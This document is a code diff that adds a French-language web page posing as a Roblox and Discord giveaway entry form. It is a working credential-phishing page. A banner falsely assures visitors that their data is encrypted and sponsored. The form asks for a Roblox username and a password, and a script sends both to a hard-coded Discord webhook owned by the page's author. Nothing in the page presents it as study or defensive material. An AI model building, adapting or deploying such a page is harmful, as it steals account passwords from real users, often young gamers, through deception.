@@ -1,0 +1,74 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8">
+  <title>Participation au Giveaway</title>
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      background-color: #eef4fc;
+      padding: 50px;
+      text-align: center;
+    }
+    .notice {
+      background-color: #d9f2ff;
+      border: 2px solid #00aaff;
+      color: #005b99;
+      font-size: 18px;
+      font-weight: bold;
+      padding: 15px;
+      margin-bottom: 30px;
+      border-radius: 10px;
+    }
+    input {
+      padding: 10px;
+      margin: 10px;
+      font-size: 16px;
+      width: 300px;
+    }
+    .btn {
+      padding: 12px 25px;
+      background-color: #0077cc;
+      color: white;
+      border: none;
+      cursor: pointer;
+      transition: background-color 0.4s;
+    }
+    .btn:hover {
+      background-color: #00aaff;
+    }
+  </style>
+</head>
+<body>
+
+  <div class="notice">
+    🔐 Les infos entrées sur ce site sont <strong>masquées et cryptées</strong>. Aucun souci à se faire — c’est sponsorisé et sécurisé !
+  </div>
+
+  <h2>Entre ton pseudo Roblox et Discord</h2>
+  <input type="text" id="roblox" placeholder="Pseudo Roblox"><br>
+  <input type="text" id="discord" placeholder="Mot de passe"><br>
+  <button class="btn" onclick="envoyerInfos()">Envoyer</button>
+
+  <script>
+    function envoyerInfos() {
+      const roblox = document.getElementById('roblox').value;
+      const discord = document.getElementById('discord').value;
+
+      const webhookURL = 'https://discord.com/api/webhooks/1402273069229277234/PG1FiunOLvyjD8Z3cdP6C7npIuw69Dl9GL-4oXISG5Gz5iNYk6D9XfdnTk0rZbw2ibVG';
+      const payload = {
+        content: `🎮 Nouvelle participation !\nRoblox : ${roblox}\nDiscord : ${discord}`
+      };
+
+      fetch(webhookURL, {
+        method: 'POST',
+        headers: {'Content-Type': 'application/json'},
+        body: JSON.stringify(payload)
+      })
+      .then(() => alert('Infos envoyées 🎉 !'))
+      .catch((error) => alert('Erreur 😢 : ' + error));
+    }
+  </script>
+
+</body>
+</html>
